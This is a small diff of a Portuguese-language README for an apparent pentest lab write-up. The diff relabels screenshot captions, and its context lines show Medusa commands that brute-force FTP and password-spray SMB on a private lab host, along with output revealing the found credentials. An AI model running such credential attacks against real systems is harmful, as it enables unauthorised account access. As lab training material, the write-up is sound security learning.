@@ -24,7 +24,7 @@ medusa -h 192.168.56.101 -U usuario.txt -P senhas.txt -M ftp
 ```
 Resultado: `ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]`
 
-![Evidência FTP](images/Capturar.PNG)
+![Evidência Nmap](images/Capturar.PNG)
 
 ### 3. Password Spraying em SMB (Medusa)
 ```bash
@@ -32,9 +32,9 @@ medusa -h 192.168.56.101 -U usuario.txt -p msfadmin -M smbnt
 ```
 Resultado: `ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]`
 
-![Evidência SMB](images/smb.PNG)
+![Evidência FTP](images/smb.PNG)
 
-![Wordlists](images/usuario.PNG)
+![Evidência SMB](images/usuario.PNG)
 
 
 ## Medidas de Mitigação
